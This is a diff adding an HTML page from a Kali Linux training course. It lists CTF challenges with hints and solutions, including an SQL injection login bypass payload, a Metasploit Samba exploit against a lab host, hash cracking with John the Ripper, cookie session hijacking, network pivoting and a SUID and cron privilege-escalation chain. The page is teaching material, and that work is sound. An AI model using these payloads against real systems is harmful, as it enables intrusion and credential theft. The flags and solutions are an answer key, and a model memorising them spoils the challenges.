@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="CTF Challenge Arena — 21 hands-on Kali Linux CTF challenges with progressive hints and full solutions. Beginner to Advanced.">
+<meta name="color-scheme" content="dark light">
+<title>🏴 CTF Challenge Arena — CyberSkills Kali Linux</title>
+<meta property="og:type" content="website">
+<meta property="og:title" content="🏴 CTF Challenge Arena — 21 Kali Linux Capture The Flag Challenges">
+<meta property="og:description" content="21 hands-on CTF challenges: 7 beginner, 7 intermediate, 7 advanced. 8,050 possible points. Hints, solutions, and scoring ranks from Script Kiddie to Red Team Operator.">
+<meta property="og:site_name" content="CyberSkills Kali Linux">
+<meta property="og:locale" content="en_US">
+<meta property="og:url" content="https://advent06564.github.io/cyber-chop/modules/ctf-challenges.html">
+<meta property="og:image" content="https://advent06564.github.io/cyber-chop/images/og-banner.svg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:type" content="image/svg+xml">
+<meta name="twitter:image" content="https://advent06564.github.io/cyber-chop/images/og-banner.svg">
+<meta property="og:image:alt" content="CyberSkills Kali Linux — cybersecurity course banner with shield and lock icon on dark background">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="🏴 CTF Challenge Arena — 21 Kali Linux Challenges">
+<meta name="twitter:description" content="Test your skills: Linux, recon, web apps, exploitation, cracking, forensics. 21 challenges across 3 difficulty tiers.">
+<meta name="robots" content="index, follow">
+<link rel="canonical" href="https://advent06564.github.io/cyber-chop/modules/ctf-challenges.html">
+<link rel="stylesheet" href="../css/style.css">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔐</text></svg>">
+</head>
+<body>
+<nav class="sidebar" aria-label="Course navigation">
+    <div class="sidebar-header"><a href="../index.html" class="logo"><span class="icon">🔐</span><span>CyberSkills</span></a><div class="subtitle">Kali Linux Edition</div></div>
+    <div class="sidebar-nav">
+        <div class="nav-section">Course Home</div><a href="../index.html">🏠 Course Overview</a>
+        <div class="nav-section">Core Modules</div>
+        <a href="01-foundations.html">01 Foundations</a><a href="02-reconnaissance.html">02 Recon</a><a href="03-vulnerability-analysis.html">03 Vuln</a><a href="04-web-app-security.html">04 Web App</a><a href="05-exploitation.html">05 Exploit</a><a href="06-passwords-wireless.html">06 Passwords</a><a href="07-defense-forensics.html">07 Defense</a>
+        <div class="nav-section">Career</div><a href="08-soft-skills.html">08 Soft Skills</a><a href="09-budget-paths.html">09 Budget Paths</a>
+        <div class="nav-section">Resources</div><a href="ai-prompt-library.html">🤖 AI Library</a><a href="ctf-challenges.html" class="active">🏴 CTF Arena <span class="badge">NEW</span></a><a href="progress.html">📊 Progress Dashboard</a>
+    </div>
+    <div class="sidebar-footer"><button id="theme-toggle" class="theme-toggle">🌙 Dark Mode</button></div>
+</nav>
+<div class="sidebar-overlay"></div><div class="main-content" role="main"><div class="top-bar"><button id="menu-toggle" class="menu-toggle">☰</button><strong>CTF Challenge Arena</strong></div>
+<div class="content-container">
+<div class="breadcrumbs"><a href="../index.html">Home</a> / <strong>CTF Challenge Arena</strong></div>
+<div class="module-header"><h1>🏴 CTF Challenge Arena: Kali Linux Edition</h1><div class="module-meta"><span class="meta-tag meta-level">🏆 21 Challenges</span><span class="meta-tag meta-category">🎯 8,050 Max Pts</span></div></div>
+
+<blockquote><strong>21 hands-on Capture The Flag challenges aligned to each course module.</strong> Three difficulty tiers: 🌱 Beginner → ⚔️ Intermediate → 💀 Advanced. Each challenge includes scenario, objectives, 4 progressive hints, and full solution path.</blockquote>
+
+<h2>📊 Challenge Matrix</h2>
+<table>
+<thead><tr><th>Module</th><th>🌱 Beginner (100 pts)</th><th>⚔️ Intermediate (250 pts)</th><th>💀 Advanced (500 pts)</th></tr></thead>
+<tbody>
+<tr><td><strong>M01</strong> Foundations</td><td>B01: The Lost Key</td><td>I01: Permission Maze</td><td>A01: The Hidden Service</td></tr>
+<tr><td><strong>M02</strong> Recon</td><td>B02: Who Owns This?</td><td>I02: Silent Enumeration</td><td>A02: The Ghost Network</td></tr>
+<tr><td><strong>M03</strong> Vuln Analysis</td><td>B03: Scanner Says What?</td><td>I03: False Flag</td><td>A03: Zero-Day Hunt</td></tr>
+<tr><td><strong>M04</strong> Web App</td><td>B04: Login Bypass</td><td>I04: Cookie Monster</td><td>A04: Blind Trust</td></tr>
+<tr><td><strong>M05</strong> Exploitation</td><td>B05: First Blood</td><td>I05: Pivot King</td><td>A05: Root of All Evil</td></tr>
+<tr><td><strong>M06</strong> Passwords</td><td>B06: Hash Hunter</td><td>I06: The Great Crack-Off</td><td>A06: Ghost in the Air</td></tr>
+<tr><td><strong>M07</strong> Defense</td><td>B07: Packet Detective</td><td>I07: Deleted but Not Gone</td><td>A07: The Breach Timeline</td></tr>
+</tbody>
+</table>
+
+<h2>🏆 Scoring & Ranks</h2>
+<table>
+<thead><tr><th>Rank</th><th>Points</th><th>Title</th></tr></thead>
+<tbody>
+<tr><td>🟢</td><td>0-700</td><td>Script Kiddie</td></tr>
+<tr><td>🔵</td><td>701-2,100</td><td>Security Analyst</td></tr>
+<tr><td>🟣</td><td>2,101-4,200</td><td>Penetration Tester</td></tr>
+<tr><td>🟠</td><td>4,201-7,350</td><td>Senior Pentester</td></tr>
+<tr><td>🔴</td><td>7,351+</td><td>Red Team Operator</td></tr>
+</tbody>
+</table>
+
+<h2>🌱 Beginner Challenges (100 pts each)</h2>
+
+<h3>B01: The Lost Key <span class="badge-free" style="margin-left:0.5rem">Linux</span></h3>
+<p><strong>Scenario:</strong> Find a hidden base64-encoded key, decode it, locate and run the script it points to. <em>Tools: find, cat, base64, chmod.</em></p>
+<details><summary>🔍 Hint 1</summary><div class="details-content">Files starting with a dot are hidden. Use <code>ls -la</code> to see them.</div></details>
+<details><summary>🔍 Hint 2</summary><div class="details-content"><code>find /home/challenge -name ".*" -type f</code></div></details>
+<details><summary>🔍 Hint 3</summary><div class="details-content"><code>cat file | base64 -d</code> decodes the content.</div></details>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>find /home/challenge -name ".secret_key" -type f
+cat /home/challenge/.secret_key | base64 -d
+chmod +x /opt/scripts/unlock.sh && /opt/scripts/unlock.sh
+# Flag: CTF{l1nux_n4v1g4t10n_m4st3r}</code></pre></div></details>
+
+<h3>B04: Login Bypass <span class="badge-free" style="margin-left:0.5rem">Web</span></h3>
+<p><strong>Scenario:</strong> Bypass a login form using SQL injection. The query is: <code>SELECT * FROM users WHERE username='INPUT' AND password='INPUT'</code>.</p>
+<details><summary>🔍 Hint 1</summary><div class="details-content">In SQL, <code>--</code> starts a comment. Try making the password check a comment.</div></details>
+<details><summary>🔍 Hint 2</summary><div class="details-content">Try <code>admin'</code> in username. If you get a SQL error → injection confirmed!</div></details>
+<details><summary>🔍 Hint 3</summary><div class="details-content">Username: <code>admin' --</code> (space after --), Password: anything.</div></details>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>Username: admin' -- 
+Password: anything
+# Query becomes: SELECT * FROM users WHERE username='admin' --' AND password='anything'
+# Everything after -- is ignored!
+# Flag: CTF{sql_1nj3ct10n_byp4ss_m4st3r}</code></pre></div></details>
+
+<h3>B05: First Blood <span class="badge-free" style="margin-left:0.5rem">Exploit</span></h3>
+<p><strong>Scenario:</strong> Exploit Metasploitable's Samba service using Metasploit to get a root shell and read <code>/root/flag.txt</code>.</p>
+<details><summary>🔍 Hint 1</summary><div class="details-content">In msfconsole: <code>search samba</code>. Look for <code>usermap_script</code>.</div></details>
+<details><summary>🔍 Hint 2</summary><div class="details-content"><code>use exploit/multi/samba/usermap_script</code></div></details>
+<details><summary>🔍 Hint 3</summary><div class="details-content">Set <code>RHOSTS</code>, <code>LHOST</code>, <code>RPORT 139</code>. Don't forget your Kali IP!</div></details>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>msfconsole
+use exploit/multi/samba/usermap_script
+set RHOSTS 192.168.56.101; set LHOST 192.168.56.1
+set RPORT 139; run
+whoami  # → root
+cat /root/flag.txt
+# Flag: CTF{f1rst_m3t4spl01t_3xpl01t}</code></pre></div></details>
+
+<h3>B06: Hash Hunter <span class="badge-free" style="margin-left:0.5rem">Cracking</span></h3>
+<p><strong>Scenario:</strong> Crack an MD5 hash using John the Ripper or Hashcat with the rockyou wordlist.</p>
+<details><summary>🔍 Hint 1</summary><div class="details-content">The hash is raw MD5 (32 hex characters). John needs <code>user:hash</code> format.</div></details>
+<details><summary>🔍 Hint 2</summary><div class="details-content"><code>echo "victim:HASH" > hash.txt && john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt</code></div></details>
+<details><summary>✅ Solution</summary><div class="details-content"><pre><code>echo "victim:2ab96390c7dbe3439de74d0c9b0b1767" > hash.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+john --show hash.txt
+# Flag: CTF{hunter2}</code></pre></div></details>
+
+<h2>⚔️ Intermediate Challenges (250 pts each)</h2>
+
+<h3>I01: Permission Maze <span class="badge-paid" style="margin-left:0.5rem">Linux</span></h3>
+<p><strong>Scenario:</strong> 4 users each hold a flag piece. Navigate Linux permissions, SUID binaries, and group memberships to assemble the full flag.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># Alice's piece (security group): cat /home/alice/flag_part1.txt
+# Bob's piece (via SUID): /usr/local/bin/read_bob_flag
+# Carol's piece (shared group as dave): cat /home/carol/flag_part3.txt
+# Dave's piece (world-exec): /home/dave/get_flag.sh
+# Flag: CTF{p3rm1ss10n_m4z3_m4st3r_1n_l1nux}</code></pre></div></details>
+
+<h3>I04: Cookie Monster <span class="badge-paid" style="margin-left:0.5rem">Web</span></h3>
+<p><strong>Scenario:</strong> A web app uses sequential session tokens. Hijack an admin session by manipulating your cookie value.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Login as user1 → cookie: session=1002
+# 2. In Burp Repeater, change cookie to session=1001
+# 3. GET /admin → FLAG: CTF{c00k13_m0nst3r_s35510n_h1j4ck}
+# Lesson: Sequential tokens = broken auth. Use UUID4.</code></pre></div></details>
+
+<h3>I05: Pivot King <span class="badge-paid" style="margin-left:0.5rem">Exploit</span></h3>
+<p><strong>Scenario:</strong> Compromise Host A, discover an internal network, and pivot through it to attack Host B.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Get Meterpreter on Host A
+# 2. ifconfig → discover 172.16.0.10 (internal interface)
+# 3. background → use post/multi/manage/autoroute
+# 4. set SESSION 1; set SUBNET 172.16.0.0/24; run
+# 5. Scan + exploit Host B through the pivot
+# Flag: CTF{p1v0t_k1ng_l4t3r4l_m0v3m3nt}</code></pre></div></details>
+
+<h2>💀 Advanced Challenges (500 pts each)</h2>
+
+<h3>A01: The Hidden Service <span class="badge-pro" style="margin-left:0.5rem">Linux</span></h3>
+<p><strong>Scenario:</strong> A compromised server has a hidden backdoor that masks its process, communicates via ICMP covert channel, and persists through systemd. Find and neutralize it.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Check network connections: ss -tulpn (finds hidden processes)
+# 2. Check unusual systemd services: systemctl list-units --type=service
+# 3. Inspect /usr/local/sbin/systemd-helper → ICMP covert channel
+# 4. Check /etc/backdoor_config → "active"
+# 5. Decode ICMP payload: xxd -r -p
+# Flag: CTF{h1dd3n_pr0c3ss_dns_tunn3l}</code></pre></div></details>
+
+<h3>A04: Blind Trust <span class="badge-pro" style="margin-left:0.5rem">Web</span></h3>
+<p><strong>Scenario:</strong> Discover a hidden API endpoint, exploit blind SQL injection in a date parameter, extract the admin password hash character by character, crack it, and access the admin panel.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># 1. Fuzz for endpoints → /api/admin/users (403 exists!)
+# 2. Blind SQLi in /api/report?from=: ' OR 1=1-- vs ' OR 1=2--
+# 3. Extract hash char-by-char using boolean blind
+# 4. Crack hash → construct X-Admin-Token
+# 5. Access admin endpoint → Flag: CTF{bl1nd_sql1_t1m3_b4s3d_3xtr4ct10n}</code></pre></div></details>
+
+<h3>A05: Root of All Evil <span class="badge-pro" style="margin-left:0.5rem">Exploit</span></h3>
+<p><strong>Scenario:</strong> Chain three vulnerabilities: PATH hijacking a SUID binary → escalate to a different user → exploit a writable cron job → root.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># www-data → [PATH hijack SUID /usr/local/bin/status_check] → webadmin
+# webadmin  → [write /opt/maintenance/custom.sh] → root (cron executes it)
+# Flag: CTF{pr1v3sc_ch41n_su1d_cr0n_r00t}</code></pre></div></details>
+
+<h3>A07: The Breach Timeline <span class="badge-pro" style="margin-left:0.5rem">Forensics</span></h3>
+<p><strong>Scenario:</strong> Given a PCAP, disk image, and memory dump, reconstruct the complete attack timeline from initial compromise to data exfiltration.</p>
+<details><summary>✅ Quick Solution</summary><div class="details-content"><pre><code># PCAP: Find initial SQLi at 14:32:05 → web shell upload at 14:35:22
+# Disk: Recover shell.php, backdoor binary, .attacker_flag
+# Memory: Find backdoor process (PID 2345) + C2 connection
+# Timeline reconstructs: SQLi → web shell → backdoor → privesc → loot
+# Flag: CTF{t1m3l1n3_r3c0nstruct10n_m4st3r}</code></pre></div></details>
+
+<hr>
+<h2>📊 Scoring Summary</h2>
+<table>
+<thead><tr><th>Level</th><th>Challenges</th><th>Points Each</th><th>Total</th></tr></thead>
+<tbody>
+<tr><td>🌱 Beginner</td><td>7</td><td>100</td><td>700</td></tr>
+<tr><td>⚔️ Intermediate</td><td>7</td><td>250</td><td>1,750</td></tr>
+<tr><td>💀 Advanced</td><td>7</td><td>500</td><td>3,500</td></tr>
+<tr><td><strong>TOTAL</strong></td><td><strong>21</strong></td><td>—</td><td><strong>8,050</strong></td></tr>
+</tbody>
+</table>
+
+<div class="callout callout-tip">
+    <strong>⚡ Pro Tip:</strong> Don't just read the solutions — attempt each challenge first. The learning happens in the struggle. Hints are there to prevent complete frustration, not to shortcut the process.
+</div>
+
+<div class="callout callout-purple">
+    <strong>🤖 AI-Assisted CTF Strategy:</strong> When stuck, try: <em>"I'm working on [TOPIC] challenge. I've tried [X, Y, Z]. Without giving the answer, what approach should I consider next?"</em>
+</div>
+
+<p style="text-align:center;margin-top:var(--space-xl)"><em>For the complete challenge set with all 21 detailed scenarios, environment setup scripts, full hint chains, and step-by-step solutions, see the <a href="../../modules/appendix-ctf-challenges.md" target="_blank">markdown version</a>.</em></p>
+
+<div class="nav-buttons">
+<a href="ai-prompt-library.html" class="nav-btn prev">AI Prompt Library</a>
+<a href="01-foundations.html" class="nav-btn next">Module 01: Foundations</a>
+</div>
+</div></div>
+<button class="back-to-top">↑</button>
+<script src="../js/app.js"></script>
+<script src="../js/progress.js"></script>
+</body>
+</html>
